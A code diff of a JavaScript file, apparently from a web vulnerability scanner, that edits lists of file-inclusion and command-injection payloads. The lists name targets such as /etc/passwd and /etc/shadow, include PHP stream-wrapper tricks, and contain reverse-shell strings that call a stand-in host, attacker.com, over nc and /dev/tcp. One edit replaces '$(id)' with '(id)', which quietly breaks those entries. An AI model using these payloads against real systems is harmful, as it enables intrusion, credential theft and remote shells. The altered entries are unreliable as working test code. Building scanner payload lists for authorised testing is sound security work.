@@ -268,7 +268,7 @@ const LFI_PAYLOADS = [
     "/etc/passwd", "/etc/hosts", "/etc/shadow", "/etc/group",
     "../../windows/win.ini", "..\\..\\windows\\win.ini",
     "C:\\windows\\win.ini", "C:\\windows\\system32\\drivers\\etc\\hosts",
-    "../../../../../../../../etc/passwd", "..\..\..\..\..\..\..\..\etc\passwd",
+    "../../../../../../../../etc/passwd", "..\\..\\..\\..\\..\\..\\..\\..\\etc\\passwd",
     "php://filter/read=convert.base64-encode/resource=index.php",
     "php://input", "data://text/plain,<?php phpinfo();?>",
     "expect://ls", "zip://archive.zip%23file.txt",
@@ -288,7 +288,7 @@ const LFI_PAYLOADS = [
 const CMDI_PAYLOADS = [
     "; id", "; whoami", "; pwd", "; ls -la", "; cat /etc/passwd",
     "| id", "| whoami", "| pwd", "| ls", "| cat /etc/passwd",
-    "`id`", "`whoami`", "$(id)", "$(whoami)",
+    "`id`", "`whoami`", "(id)", "(whoami)",
     "& id", "&& id", "|| id", ";id;", "|id|",
     ";nc -e /bin/sh attacker.com 4444", ";bash -i >& /dev/tcp/attacker.com/4444 0>&1",
     "';id;'", "';whoami;'", "'|id|'", "'|whoami|'",
